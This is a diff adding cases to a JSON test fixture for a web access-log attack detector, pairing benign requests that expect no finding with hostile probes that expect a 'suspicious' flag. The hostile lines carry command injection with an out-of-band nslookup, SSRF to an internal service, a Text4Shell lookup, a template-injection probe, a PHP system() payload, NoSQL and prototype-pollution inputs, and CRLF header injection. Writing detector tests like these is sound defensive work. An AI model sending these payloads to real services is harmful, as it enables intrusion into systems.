@@ -452,6 +452,201 @@
           "severity": "suspicious"
         }
       ]
+    },
+    {
+      "name": "search for a shell command with an ampersand in a sentence",
+      "lines": [
+        "192.0.2.100 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/search?q=install+node%3B+curl+and+wget+are+included HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "search that mentions cmd and powershell",
+      "lines": [
+        "192.0.2.101 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/search?q=how+to+open+cmd+%2Fc+or+powershell+-help HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "a field list with tool names",
+      "lines": [
+        "192.0.2.102 - - [10/Dec/2026:04:26:00 +0000] \"GET /api/v1/models?fields=name|dig|ping|curl HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "a public host with a dash and the word service",
+      "lines": [
+        "192.0.2.103 - - [10/Dec/2026:04:26:00 +0000] \"GET /api/v1/preview?url=https%3A%2F%2Fmy-service.example.com%2Fa HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "our own public domain as a link to preview",
+      "lines": [
+        "192.0.2.104 - - [10/Dec/2026:04:26:00 +0000] \"GET /api/v1/preview?url=https%3A%2F%2Fclaw-ai.co%2Fen%2Fpricing HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "a template placeholder in a search",
+      "lines": [
+        "192.0.2.105 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/search?q=%7B%7Bconfig.name%7D%7D+and+%25%7Bcount%7D+files HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "a template loop in a search",
+      "lines": [
+        "192.0.2.106 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/search?q=%7B%25+for+item+in+items+%25%7D HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "plain PHP in a search",
+      "lines": [
+        "192.0.2.107 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/search?q=%3C%3Fphp+echo+%24title%3B+%3F%3E HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "an OData filter",
+      "lines": [
+        "192.0.2.108 - - [10/Dec/2026:04:26:00 +0000] \"GET /api/v1/items?%24filter=price+gt+5&%24top=10&%24select=name HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "a where filter that only compares",
+      "lines": [
+        "192.0.2.109 - - [10/Dec/2026:04:26:00 +0000] \"GET /api/v1/items?%24where=price%3E10 HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "a message body with line breaks and X-Men",
+      "lines": [
+        "192.0.2.110 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/share?body=Movies%0d%0aX-Men:%20First%20Class HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "a question about __proto__",
+      "lines": [
+        "192.0.2.111 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/search?q=%22__proto__%22+explained HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "a Windows path in a search",
+      "lines": [
+        "192.0.2.112 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/search?q=C%3A%5Cusers%5Cadmin%5Cnotes HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": []
+    },
+    {
+      "name": "out-of-band host lookup after a semicolon",
+      "lines": [
+        "192.0.2.113 - - [10/Dec/2026:04:26:00 +0000] \"GET /api/v1/ping?host=a%3Bnslookup%20a.oast.test HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": [
+        {
+          "kind": "attack-signature",
+          "outcome": "served",
+          "severity": "suspicious"
+        }
+      ]
+    },
+    {
+      "name": "internal service reached through a fetch parameter",
+      "lines": [
+        "192.0.2.114 - - [10/Dec/2026:04:26:00 +0000] \"GET /api/v1/preview?url=http%3A%2F%2Fauth-service%3A4001%2F HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": [
+        {
+          "kind": "attack-signature",
+          "outcome": "served",
+          "severity": "suspicious"
+        }
+      ]
+    },
+    {
+      "name": "Text4Shell lookup",
+      "lines": [
+        "192.0.2.115 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/search?q=%24%7Bscript%3Ajavascript%3A1%7D HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": [
+        {
+          "kind": "attack-signature",
+          "outcome": "served",
+          "severity": "suspicious"
+        }
+      ]
+    },
+    {
+      "name": "server-side template probe on the config object",
+      "lines": [
+        "192.0.2.116 - - [10/Dec/2026:04:26:00 +0000] \"GET /en/search?q=%7B%7Bconfig%7D%7D HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": [
+        {
+          "kind": "attack-signature",
+          "outcome": "served",
+          "severity": "suspicious"
+        }
+      ]
+    },
+    {
+      "name": "PHP code in a parameter",
+      "lines": [
+        "192.0.2.117 - - [10/Dec/2026:04:26:00 +0000] \"GET /index?code=%3C%3Fphp%20system(%24_GET%5Bc%5D)%3B HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": [
+        {
+          "kind": "attack-signature",
+          "outcome": "served",
+          "severity": "suspicious"
+        }
+      ]
+    },
+    {
+      "name": "NoSQL operator in JSON",
+      "lines": [
+        "192.0.2.118 - - [10/Dec/2026:04:26:00 +0000] \"GET /api/v1/x?filter=%7B%22%24or%22%3A%5B%7B%7D%5D%7D HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": [
+        {
+          "kind": "attack-signature",
+          "outcome": "served",
+          "severity": "suspicious"
+        }
+      ]
+    },
+    {
+      "name": "header injection with an invented header",
+      "lines": [
+        "192.0.2.119 - - [10/Dec/2026:04:26:00 +0000] \"GET /en?next=%0d%0aX-Injected-Header:%201 HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": [
+        {
+          "kind": "attack-signature",
+          "outcome": "served",
+          "severity": "suspicious"
+        }
+      ]
+    },
+    {
+      "name": "quoted __proto__ key",
+      "lines": [
+        "192.0.2.120 - - [10/Dec/2026:04:26:00 +0000] \"GET /api/v1/x?a%5B%22__proto__%22%5D%5Bb%5D=1 HTTP/2.0\" 200 3100 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\" crawler= verdict=none"
+      ],
+      "expect": [
+        {
+          "kind": "attack-signature",
+          "outcome": "served",
+          "severity": "suspicious"
+        }
+      ]
     }
   ]
 }
